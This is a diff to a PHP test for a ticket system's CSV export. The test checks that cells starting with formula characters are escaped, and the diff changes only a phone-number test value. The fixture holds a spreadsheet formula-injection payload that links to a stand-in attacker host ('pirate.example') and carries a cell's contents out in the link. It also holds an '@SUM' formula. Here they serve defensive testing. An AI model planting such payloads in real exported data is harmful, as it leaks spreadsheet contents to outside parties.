@@ -57,12 +57,12 @@ test('an administrator exports the tickets as a CSV file', function () {
 
 test('a cell that looks like a formula is exported as plain text', function () {
     Ticket::factory()->pendingValidation()->create(['title' => '=HYPERLINK("http://pirate.example/?"&A1;"Cliquez")']);
-    Ticket::factory()->for(User::factory()->create(['name' => '@SUM(1+1)']), 'requester')->pendingValidation()->create(['title' => '+33 6 12 34 56 78']);
+    Ticket::factory()->for(User::factory()->create(['name' => '@SUM(1+1)']), 'requester')->pendingValidation()->create(['title' => '+33 6 39 98 12 34']);
 
     $rows = exportedRows($this->actingAs($this->admin)->get('/admin/tickets/export')->streamedContent());
 
     expect($rows[1][2])->toStartWith("'=HYPERLINK")
-        ->and($rows[2][2])->toBe("'+33 6 12 34 56 78")
+        ->and($rows[2][2])->toBe("'+33 6 39 98 12 34")
         ->and($rows[2][6])->toBe("'@SUM(1+1)");
 });
 
